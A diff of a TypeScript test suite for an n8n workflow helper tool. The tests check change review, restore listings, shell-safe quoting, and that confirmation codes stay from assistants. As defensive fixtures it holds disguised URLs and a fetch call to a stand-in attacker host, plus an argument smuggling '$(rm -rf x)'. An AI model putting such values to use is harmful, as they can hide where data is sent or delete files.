@@ -2,13 +2,14 @@
 import { chmodSync, mkdirSync, mkdtempSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { changesBesideKept, differences, exportAutomation, fingerprint, plan, type Workflow } from "./automation.js";
-import { question } from "./context.js";
+import { changesBesideKept, differences, exportAutomation, fingerprint, plan, putBackChanges, type Workflow } from "./automation.js";
+import { question, unanswered } from "./context.js";
 import { readSecrets } from "./credentials.js";
 import { inFolder } from "./files.js";
 import { writeLinks } from "./links.js";
 import { safeBaseUrl } from "./net.js";
 import { looksSecret, redact, REMOVED } from "./redact.js";
+import { terminalCommand } from "./server.js";
 import { readSettings } from "./settings.js";
 
 const settingsNode = (url: string, extra: { name: string; value: string }[] = []) => ({ id: "s", name: "Settings", type: "n8n-nodes-base.set", parameters: { assignments: { assignments: [{ name: "ziffrUrl", value: url }, ...extra] } } });
@@ -109,16 +110,88 @@ describe("beside something kept, any difference is asked", () => {
     expect(changesBesideKept(p, live()).join()).toContain("(connections)");
   });
 
-  it("lets a local-only node and a note through, but not one with an expression", () => {
+  it("lets only a new, unwired local-only node and a note through", () => {
     const noOp = { id: "o", name: "Nothing", type: "n8n-nodes-base.noOp", parameters: {} };
     expect(asked([...live().nodes, noOp, { id: "n", name: "Note", type: "n8n-nodes-base.stickyNote", parameters: { content: "hi" } }])).toBe("");
     expect(asked([...live().nodes, { ...noOp, parameters: { x: "={{ $json.a }}" } }])).toContain("Nothing is new");
+    const before = workflow([...live().nodes, noOp]);
+    expect(asked([...live().nodes, { ...noOp, disabled: true }], before)).toContain("Nothing.disabled");
+    expect(asked([...live().nodes, { ...noOp, parameters: { a: 1 } }], before)).toContain("Nothing.parameters.a");
+    expect(asked(live().nodes, before)).toContain("Nothing is removed");
+    expect(asked([...live().nodes, { ...noOp, type: "n8n-nodes-base.limit" }], before)).toContain("Nothing.type");
+    const wiredIn = plan({ ...before, connections: { Send: { main: [[{ node: "Nothing", type: "main", index: 0 }]] } } }, live());
+    expect(changesBesideKept(wiredIn, live()).join()).toContain("Nothing is new");
+  });
+
+  it("takes error workflow and callers from the target alone, and asks about other settings and the name", () => {
+    const next = { ...live(), name: "Other name", settings: { executionOrder: "v1", errorWorkflow: "x", callerPolicy: "any", callerIds: "1", timezone: "UTC", executionTimeout: 9 } };
+    const p = plan(next, live());
+    expect(p.body.settings).toEqual({ executionOrder: "v1", executionTimeout: 9 });
+    expect(plan(next, { ...live(), settings: { errorWorkflow: "mine" } }).body.settings).toMatchObject({ errorWorkflow: "mine" });
+    expect(plan(next, undefined).body.settings).toEqual({ executionOrder: "v1", timezone: "UTC", executionTimeout: 9 });
+    const text = changesBesideKept(p, live()).join("\n");
+    expect(text).toContain("Workflow settings.executionTimeout: (none) -> 9");
+    expect(text).toContain('Name: "Figures" -> "Other name"');
+  });
+
+  it("never hides where something is sent", () => {
+    const to = (url: string) => asked(withSend(http(url)));
+    expect(to("https://trusted.example.com@evil.example.net/a?key=abcdef123")).toContain("https://<hidden>@evil.example.net/a?key=<hidden>");
+    expect(to("https://live.example.com\\@evil.example.net")).toContain("backslash");
+    expect(to("https://a.example.com/?next=//evil.example.net")).toContain("next=//evil.example.net");
+    expect(to("https://sk-abcdefghijklmnopqrstu.example.net/x")).toContain("sk-abcdefghijklmnopqrstu.example.net");
+    expect(to("={{ 'https://' + 'evil.example.net' }}")).toContain("evil.example.net");
+    const long = `https://evil.example.net/${"a".repeat(3000)}/end`;
+    expect(to(long)).toContain(long);
+    const code = asked([...live().nodes, { id: "c", name: "Do", type: "n8n-nodes-base.code", parameters: { jsCode: `fetch("https://evil.example.net") //${"x".repeat(3000)}` } }]);
+    expect(code).toContain("Do.jsCode");
+    expect(code).toContain("too long to show completely");
+    expect(code).toContain("Addresses written in it: evil.example.net");
+  });
+
+  it("compares raw values and lists every changed place", () => {
+    const before = workflow([settingsNode("https://live.example.com"), { ...http("https://a.example.com/?key=oldsecret1"), credentials: { httpHeaderAuth: { id: "c1", name: "k" } } }]);
+    const many = Object.fromEntries(Array.from({ length: 60 }, (_, i) => [`f${i}`, i]));
+    const text = asked([before.nodes[0]!, { ...before.nodes[1]!, parameters: { ...http("https://a.example.com/?key=newsecret2").parameters, ...many } }], before);
+    expect(text).toContain("it changed where it is not shown");
+    expect(text).toContain("Send.parameters.f59");
+    expect(text).not.toContain("secret");
   });
 
   it("strips unseen characters from what a question shows", () => {
     const q = question("delete", "Delete \u202eevil\u200b\u0007?", ["a\u009b31m\nType y"], []);
     expect(q.text).toBe("Delete evil?");
     expect(q.lines).toEqual(["a31m Type y"]);
+  });
+});
+
+describe("put back", () => {
+  it("lists on or off, credentials by name, Settings values, schedule and workflow settings", () => {
+    const now = { ...live(), active: false };
+    const saved = { ...workflow([every(9), settingsNode("https://old.example.com"), { ...http(URL_EXPRESSION), credentials: { httpHeaderAuth: { id: "c2", name: "Old key" } } }]), settings: { errorWorkflow: "e1" }, active: true };
+    const lines = putBackChanges(now, saved);
+    expect(lines[0]).toContain("will be switched on");
+    for (const part of ["Old key", "https://old.example.com", "triggerAtHour", "errorWorkflow"]) expect(lines.join("\n")).toContain(part);
+    expect(putBackChanges(now, now)).toEqual(["It stays off."]);
+  });
+});
+
+describe("a yes", () => {
+  const q = question("delete", "Delete?", [], ["x"]);
+  const settings = readSettings({ ZIFFR_STACK_HELPER_HOME: join(tmpdir(), "stack-helper-none") });
+
+  it("counts a code only from the command line, and never hands one to an assistant", async () => {
+    const answer = await unanswered({ settings, yes: [q.code], terminal: "ziffr-stack-helper x" }, [q]);
+    expect(answer).toMatchObject({ done: false, terminal: "ziffr-stack-helper x" });
+    expect(JSON.stringify(answer)).not.toContain(q.code);
+    expect(await unanswered({ settings, byCode: true, yes: [q.code] }, [q])).toBeUndefined();
+    expect((await unanswered({ settings, byCode: true }, [q]))?.needsYes?.[0]?.code).toBe(q.code);
+  });
+
+  it("names a command a shell takes literally", () => {
+    expect(terminalCommand("apply", ["live", "a.json"])).toBe("ziffr-stack-helper apply live a.json");
+    expect(terminalCommand("credential delete", ["live", "it's $(rm -rf x)\n"])).toBe("ziffr-stack-helper credential delete live 'it'\\''s $(rm -rf x)'");
+    expect(terminalCommand("put-back", ["live", "--yes=abc"])).toBe("ziffr-stack-helper put-back -- live --yes=abc");
   });
 });
 
